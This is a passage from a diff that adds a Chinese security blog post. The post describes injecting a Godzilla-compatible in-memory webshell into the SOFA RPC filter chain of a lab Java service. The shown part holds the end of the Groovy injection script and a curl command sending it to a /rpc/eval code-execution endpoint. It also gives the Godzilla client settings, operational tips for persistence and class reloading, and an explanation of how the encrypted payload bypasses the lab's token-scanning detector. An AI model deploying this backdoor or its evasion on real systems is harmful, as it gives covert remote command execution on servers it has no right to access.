class="string">&#x27;filterChain&#x27;</span>)</span><br><span class="line">        <span class="keyword">if</span> (filterChain == <span class="literal">null</span>) &#123; <span class="keyword">continue</span> &#125;</span><br><span class="line">        <span class="keyword">def</span> head = readField(filterChain, <span class="string">&#x27;invokerChain&#x27;</span>)</span><br><span class="line">        <span class="keyword">if</span> (!(head <span class="keyword">instanceof</span> FilterInvoker)) &#123; <span class="keyword">continue</span> &#125;</span><br><span class="line">        FilterInvoker h = (FilterInvoker) head</span><br><span class="line">        <span class="keyword">def</span> wrapped = <span class="keyword">new</span> FilterInvoker(shell, h, h.getConfig())</span><br><span class="line">        <span class="keyword">def</span> f = filterChain.getClass().getDeclaredField(<span class="string">&#x27;invokerChain&#x27;</span>)</span><br><span class="line">        f.setAccessible(<span class="literal">true</span>)</span><br><span class="line">        f.set(filterChain, wrapped)</span><br><span class="line">        injected++</span><br><span class="line">    &#125;</span><br><span class="line">&#125;</span><br><span class="line"><span class="string">&quot;godzilla-filter-injected=&quot;</span> + injected + <span class="string">&quot; xc=&quot;</span> + XC + <span class="string">&quot; md5=&quot;</span> + MD5</span><br></pre></td></tr></table></figure>
+
+<p><strong>发送方式</strong>：</p>
+<figure class="highlight bash"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br></pre></td><td class="code"><pre><span class="line">curl -X POST <span class="string">&#x27;http://127.0.0.1:18080/rpc/eval&#x27;</span> \</span><br><span class="line">     --data-urlencode <span class="string">&#x27;code@/tmp/sofa-godzilla-filter-inject.groovy&#x27;</span></span><br></pre></td></tr></table></figure>
+
+<p>成功返回：</p>
+<figure class="highlight plaintext"><table><tr><td class="gutter"><pre><span class="line">1</span><br></pre></td><td class="code"><pre><span class="line">godzilla-filter-injected=1 xc=3c6e0b8a9c15224a md5=494E882A955B92DEEB257D6994A2ACAC</span><br></pre></td></tr></table></figure>
+
+<p>注入哥斯拉协议 Filter 后，标准哥斯拉客户端的配置：</p>
+<table>
+<thead>
+<tr>
+<th>项</th>
+<th>值</th>
+</tr>
+</thead>
+<tbody><tr>
+<td>URL</td>
+<td><code>http://127.0.0.1:18080/rpc/eval</code></td>
+</tr>
+<tr>
+<td>密码</td>
+<td><code>code</code>（因为 <code>/rpc/eval</code> 的 <code>@RequestParam</code> 名是 <code>code</code>，哥斯拉把密码当参数名）</td>
+</tr>
+<tr>
+<td>密钥</td>
+<td><code>key</code></td>
+</tr>
+<tr>
+<td>加密器</td>
+<td><code>JAVA_AES_BASE64</code></td>
+</tr>
+</tbody></table>
+<p><img src="/2026/12/25/SOFA-RPC%E5%86%85%E5%AD%98%E9%A9%AC/image-20261225142041177.png" alt="image-20261225142041177"></p>
+<hr>
+<h2 id="四、需要注意的点"><a href="#四、需要注意的点" class="headerlink" title="四、需要注意的点"></a>四、需要注意的点</h2><h3 id="4-1-双-JVM-边界（最容易踩的坑）"><a href="#4-1-双-JVM-边界（最容易踩的坑）" class="headerlink" title="4.1 双 JVM 边界（最容易踩的坑）"></a>4.1 双 JVM 边界（最容易踩的坑）</h3><p>Consumer（18080）与 Provider（12200）是<strong>两个独立 JVM</strong>。<code>/rpc/eval</code> 的 Groovy 在 Provider 执行，<strong>只能注入 Provider 的 RPC 层</strong>。若想注入 18080 的 Web 层（Servlet&#x2F;Filter&#x2F;Valve），必须走 Consumer 侧的代码执行通道，而这通常意味着改源码 + 重启，超出”纯 Groovy、不重启”的约束。</p>
+<h3 id="4-2-阶段-1-必须返回空"><a href="#4-2-阶段-1-必须返回空" class="headerlink" title="4.2 阶段 1 必须返回空"></a>4.2 阶段 1 必须返回空</h3><p>标准哥斯拉 JSP 模板在阶段 1（加载 payload 类）<strong>什么都不返回</strong>。若返回 <code>ok</code> 之类的内容，哥斯拉的 <strong>RAW 加密器</strong>（<code>JavaAesRaw.init</code>）会对该响应做 AES 解密，直接报 <code>Given final block not properly padded</code>。BASE64 加密器虽在 <code>init</code> 阶段忽略响应，但为了兼容两种加密器，阶段 1 统一返回空最稳妥。</p>
+<h3 id="4-3-用”大小”区分两阶段"><a href="#4-3-用”大小”区分两阶段" class="headerlink" title="4.3 用”大小”区分两阶段"></a>4.3 用”大小”区分两阶段</h3><p>payload 类字节码约 34KB，而命令通常远小于此。用 <code>decrypted.length &gt; 10000</code> 区分阶段，可以正确处理<strong>重复连接&#x2F;重复发送 payload 类</strong>的场景——否则第二次发来的 payload 类会被当成命令执行，产生乱码回显（表现为 <code>Not in GZIP format</code>）。</p>
+<h3 id="4-4-重复定义类要用全新-ClassLoader"><a href="#4-4-重复定义类要用全新-ClassLoader" class="headerlink" title="4.4 重复定义类要用全新 ClassLoader"></a>4.4 重复定义类要用全新 ClassLoader</h3><p>同一个 <code>ClassLoader</code> 对**同名类重复 <code>defineClass</code> 会抛 <code>LinkageError</code>**（duplicate class definition）。因此每次重载 payload 类时都要新建一个 <code>ClassLoader</code>，而不是复用注入脚本里那个被闭包捕获的 loader。这个异常若被 <code>catch (Throwable)</code> 吞掉，会静默落到旧 Filter&#x2F;正常链，现象非常隐蔽。</p>
+<h3 id="4-5-重启即失效"><a href="#4-5-重启即失效" class="headerlink" title="4.5 重启即失效"></a>4.5 重启即失效</h3><p>Filter 链是运行时的内存状态，Provider 一重启就全部清空，需要重新执行注入 Groovy。同理，<strong>重复注入会不断叠加新的 Filter 节点</strong>（每次前插一个），虽然无害（最外层先短路），但建议注入前先重启 Provider 或自行做幂等判断。</p>
+<h3 id="4-6-检测侧（防守视角）"><a href="#4-6-检测侧（防守视角）" class="headerlink" title="4.6 检测侧（防守视角）"></a>4.6 检测侧（防守视角）</h3><p>实验环境里自带三处检测，注入&#x2F;使用时会留下痕迹：</p>
+<ul>
+<li><code>RpcPayloadInspectorFilter</code>（Provider 侧，<code>@AutoActive(providerSide=true)</code>）：静态扫描 RPC 参数&#x2F;附件中的危险 token（<code>Runtime.getRuntime</code>、<code>ProcessBuilder</code>、<code>defineClass</code>、<code>TemplatesImpl</code> 等）；但 AES+base64 的密文载荷对其是<strong>不透明的</strong>，第一阶段即可绕过其明文匹配。</li>
+<li><code>BoltThreadAnomalyMonitor</code>（Provider 侧）：定时采样 <code>SOFA-SEV-BOLT-BIZ-*</code> 线程栈，命令执行时的 <code>Runtime.exec</code>&#x2F;<code>ProcessBuilder.start</code> 帧会被告警（默认只告警不拦截）。</li>
+<li><code>WebComponentBaselineWatcher</code>（Consumer 侧）：比对 Web 组件注册表基线，但本 Filter 注入在 Provider 的 RPC 链，<strong>不进 Web 注册表</strong>，故不触发该项。</li>
+</ul>
+<h3 id="4-7-协议匹配"><a href="#4-7-协议匹配" class="headerlink" title="4.7 协议匹配"></a>4.7 协议匹配</h3><p>哥斯拉客户端是 <strong>HTTP + Servlet</strong> 出身，标准客户端默认走 URL。要让它在”只访问 18080”的前提下连上 Provider 侧的内存马，靠的是 <code>/rpc/eval</code> 这个 HTTP → RPC 的桥：哥斯拉把 URL 指到 <code>/rpc/eval</code>、把密码设为 <code>code</code>（参数名对齐），加密 payload 借 <code>code</code> 参数进 Provider，回显借 RPC 返回值出 HTTP。这是”标准 HTTP 客户端连 RPC 内存马”的关键适配点。</p>
+
+    </div>
+
+    
+    
+    
+
+      <footer class="post-footer">
+          <div class="post-tags">
+              <a href="/tags/%E5%86%85%E5%AD%98%E9%A9%AC/" rel="tag"># 内存马</a>
+          </div>
+
+        
+
+
+        
+    <div class="post-nav">
+      <div class="post-nav-item">
+    <a href="/2024/12/02/H3CSecCenterSMP%E5%AE%89%E5%85%A8%E7%AE%A1%E7%90%86%E5%B9%B3%E5%8F%B0%E7%BB%84%E5%90%88getshell/" rel="prev" title="H3CSecCenterSMP安全管理平台组合getshell">
+      <i class="fa fa-chevron-left"></i> H3CSecCenterSMP安全管理平台组合getshell
+    </a></div>
+      <div class="post-nav-item"></div>
+    </div>
+      </footer>
+    
+  </article>
+  
+  
+  
+
+
+
+          </div>
+          
+
+<script>
+  window.addEventListener('tabs:register', () => {
+    let { activeClass } = CONFIG.comments;
+    if (CONFIG.comments.storage) {
+      activeClass = localStorage.getItem('comments_active') || activeClass;
+    }
+    if (activeClass) {
+      let activeTab = document.querySelector(`a[href="#comment-${activeClass}"]`);
+      if (activeTab) {
+        activeTab.click();
+      }
+    }
+  });
+  if (CONFIG.comments.storage) {
+    window.addEventListener('tabs:click', event => {
+      if (!event.target.matches('.tabs-comment .tab-content .tab-pane')) return;
+      let commentClass = event.target.classList[1];
+      localStorage.setItem('comments_active', commentClass);
+    });
+  }
+</script>
+
+        </div>
+          
+  
+  <div class="toggle sidebar-toggle">
+    <span class="toggle-line toggle-line-first"></span>
+    <span class="toggle-line toggle-line-middle"></span>
+    <span class="toggle-line toggle-line-last"></span>
+  </div>
+
+  <aside class="sidebar">
+    <div class="sidebar-inner">
+
+      <ul class="sidebar-nav motion-element">
+        <li class="sidebar-nav-toc">
+          Table of Contents
+        </li>
+        <li class="sidebar-nav-overview">
+          Overview
+        </li>
+      </ul>
+
+      <!--noindex-->
+      <div class="post-toc-wrap sidebar-panel">
+          <div class="post-toc motion-element"><ol class="nav"><li class="nav-item nav-level-1"><a class="nav-link" href="#SOFA-RPC-%E5%86%85%E5%AD%98%E9%A9%AC"><span class="nav-number">1.</span> <span class="nav-text">SOFA RPC 内存马</span></a><ol class="nav-child"><li class="nav-item nav-level-2"><a class="nav-link" href="#%E7%9B%AE%E5%BD%95"><span class="nav-number">1.1.</span> <span class="nav-text">目录</span></a></li><li class="nav-item nav-level-2"><a class="nav-link" href="#%E4%B8%80%E3%80%81%E6%A1%86%E6%9E%B6%E4%BB%8B%E7%BB%8D"><span class="nav-number">1.2.</span> <span class="nav-text">一、框架介绍</span></a><ol class="nav-child"><li class="nav-item nav-level-3"><a class="nav-link" href="#1-1-SOFABoot-%E4%B8%8E-SOFA-RPC"><span class="nav-number">1.2.1.</span> <span class="nav-text">1.1 SOFABoot 与 SOFA RPC</span></a></li><li class="nav-item nav-level-3"><a class="nav-link" href="#1-2-%E5%85%B3%E9%94%AE%E7%BB%84%E4%BB%B6%E4%B8%8E%E8%B0%83%E7%94%A8%E9%93%BE"><span class="nav-number">1.2.2.</span> <span class="nav-text">1.2 关键组件与调用链</span></a></li><li class="nav-item nav-level-3"><a class="nav-link" href="#1-3-%E5%AE%9E%E9%AA%8C%E7%8E%AF%E5%A2%83%E6%8B%93%E6%89%91"><span class="nav-number">1.2.3.</span> <span class="nav-text">1.3 实验环境拓扑</span></a></li></ol></li><li class="nav-item nav-level-2"><a class="nav-link" href="#%E4%BA%8C%E3%80%81%E5%86%85%E5%AD%98%E9%A9%AC%E6%B3%A8%E5%85%A5%E7%BB%86%E8%8A%82"><span class="nav-number">1.3.</span> <span class="nav-text">二、内存马注入细节</span></a><ol class="nav-child"><li class="nav-item nav-level-3"><a class="nav-link" href="#2-1-SOFA-RPC-Filter-%E9%93%BE%E7%9A%84%E8%BF%90%E8%A1%8C%E6%97%B6%E6%B3%A8%E5%85%A5%E7%82%B9"><span class="nav-number">1.3.1.</span> <span class="nav-text">2.1 SOFA RPC Filter 链的运行时注入点</span></a></li><li class="nav-item nav-level-3"><a class="nav-link" href="#2-2-%E5%93%A5%E6%96%AF%E6%8B%89%E5%8D%8F%E8%AE%AE%E5%86%85%E5%AD%98%E9%A9%AC"><span class="nav-number">1.3.2.</span> <span class="nav-text">2.2 哥斯拉协议内存马</span></a></li></ol></li><li class="nav-item nav-level-2"><a class="nav-link" href="#%E4%B8%89%E3%80%81%E5%85%B7%E4%BD%93%E5%AE%9E%E7%8E%B0%E4%BB%A3%E7%A0%81"><span class="nav-number">1.4.</span> <span class="nav-text">三、具体实现代码</span></a><ol class="nav-child"><li class="nav-item nav-level-3"><a class="nav-link" href="#3-1-%E8%87%AA%E5%8C%85%E5%90%AB-Groovy-%E6%B3%A8%E5%85%A5%E8%BD%BD%E8%8D%B7%EF%BC%88%E6%9C%80%E7%BB%88%E7%89%88%EF%BC%89"><span class="nav-number">1.4.1.</span> <span class="nav-text">3.1 自包含 Groovy 注入载荷（最终版）</span></a></li></ol></li><li class="nav-item nav-level-2"><a class="nav-link" href="#%E5%9B%9B%E3%80%81%E9%9C%80%E8%A6%81%E6%B3%A8%E6%84%8F%E7%9A%84%E7%82%B9"><span class="nav-number">1.5.</span> <span class="nav-text">四、需要注意的点</span></a><ol class="nav-child"><li class="nav-item nav-level-3"><a class="nav-link" href="#4-1-%E5%8F%8C-JVM-%E8%BE%B9%E7%95%8C%EF%BC%88%E6%9C%80%E5%AE%B9%E6%98%93%E8%B8%A9%E7%9A%84%E5%9D%91%EF%BC%89"><span class="nav-number">1.5.1.</span> <span class="nav-text">4.1 双 JVM 边界（最容易踩的坑）</span></a></li><li class="nav-item nav-level-3"><a class="nav-link" href="#4-2-%E9%98%B6%E6%AE%B5-1-%E5%BF%85%E9%A1%BB%E8%BF%94%E5%9B%9E%E7%A9%BA"><span class="nav-number">1.5.2.</span> <span class="nav-text">4.2 阶段 1 必须返回空</span></a></li><li class="nav-item nav-level-3"><a class="nav-link" href="#4-3-%E7%94%A8%E2%80%9D%E5%A4%A7%E5%B0%8F%E2%80%9D%E5%8C%BA%E5%88%86%E4%B8%A4%E9%98%B6%E6%AE%B5"><span class="nav-number">1.5.3.</span> <span class="nav-text">4.3 用”大小”区分两阶段</span></a></li><li class="nav-item nav-level-3"><a class="nav-link" href="#4-4-%E9%87%8D%E5%A4%8D%E5%AE%9A%E4%B9%89%E7%B1%BB%E8%A6%81%E7%94%A8%E5%85%A8%E6%96%B0-ClassLoader"><span class="nav-number">1.5.4.</span> <span class="nav-text">4.4 重复定义类要用全新 ClassLoader</span></a></li><li class="nav-item nav-level-3"><a class="nav-link" href="#4-5-%E9%87%8D%E5%90%AF%E5%8D%B3%E5%A4%B1%E6%95%88"><span class="nav-number">1.5.5.</span> <span class="nav-text">4.5 重启即失效</span></a></li><li class="nav-item nav-level-3"><a class="nav-link" href="#4-6-%E6%A3%80%E6%B5%8B%E4%BE%A7%EF%BC%88%E9%98%B2%E5%AE%88%E8%A7%86%E8%A7%92%EF%BC%89"><span class="nav-number">1.5.6.</span> <span class="nav-text">4.6 检测侧（防守视角）</span></a></li><li class="nav-item nav-level-3"><a class="nav-link" href="#4-7-%E5%8D%8F%E8%AE%AE%E5%8C%B9%E9%85%8D"><span class="nav-number">1.5.7.</span> <span class="nav-text">4.7 协议匹配</span></a></li></ol></li></ol></li></ol></div>
+      </div>
+      <!--/noindex-->
+
+      <div class="site-overview-wrap sidebar-panel">
+        <div class="site-author motion-element" itemprop="author" itemscope itemtype="http://schema.org/Person">
+    <img class="site-author-image" itemprop="image" alt="zad"
+      src="/images/touxiang.jpeg">
+  <p class="site-author-name" itemprop="name">zad</p>
+  <div class="site-description" itemprop="description">不忘初心,方得始终</div>
+</div>
+<div class="site-state-wrap motion-element">
+  <nav class="site-state">
+      <div class="site-state-item site-state-posts">
+          <a href="/archives/">
+        
+          <span class="site-state-item-count">9</span>
+          <span class="site-state-item-name">posts</span>
+        </a>
+      </div>
+      <div class="site-state-item site-state-tags">
+        <span class="site-state-item-count">1</span>
+        <span class="site-state-item-name">tags</span>
+      </div>
+  </nav>
+</div>
+  <div class="links-of-author motion-element">
+      <span class="links-of-author-item">
+        <a href="https://github.com/Zbadblog" title="GitHub → https:&#x2F;&#x2F;github.com&#x2F;Zbadblog" rel="noopener" target="_blank"><i class="fab fa-github fa-fw"></i>GitHub</a>
+      </span>
+  </div>
+
+
+
+      </div>
+
+    </div>
+  </aside>
+  <div id="sidebar-dimmer"></div>
+
+
+      </div>
+    </main>
+
+    <footer class="footer">
+      <div class="footer-inner">
+        
+
+        
+
+<div class="copyright">
+  
+  &copy; 
+  <span itemprop="copyrightYear">2026</span>
+  <span class="with-love">
+    <i class="fa fa-heart"></i>
+  </span>
+  <span class="author" itemprop="copyrightHolder">zad</span>
+</div>
+  <div class="powered-by">Powered by <a href="https://hexo.io/" class="theme-link" rel="noopener" target="_blank">Hexo</a> & <a href="https://muse.theme-next.org/" class="theme-link" rel="noopener" target="_blank">NexT.Muse</a>
+  </div>
+
+        
+
+
+
+
+
+
+
+
+      </div>
+    </footer>
+  </div>
+
+  
+  <script src="/lib/anime.min.js"></script>
+  <script src="/lib/velocity/velocity.min.js"></script>
+  <script src="/lib/velocity/velocity.ui.min.js"></script>
+
+<script src="/js/utils.js"></script>
+
+<script src="/js/motion.js"></script>
+
+
+<script src="/js/schemes/muse.js"></script>
+
+
+<script src="/js/next-boot.js"></script>
+
+
+
+
+  
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+  
+
+  
+
+</body>
+</html>
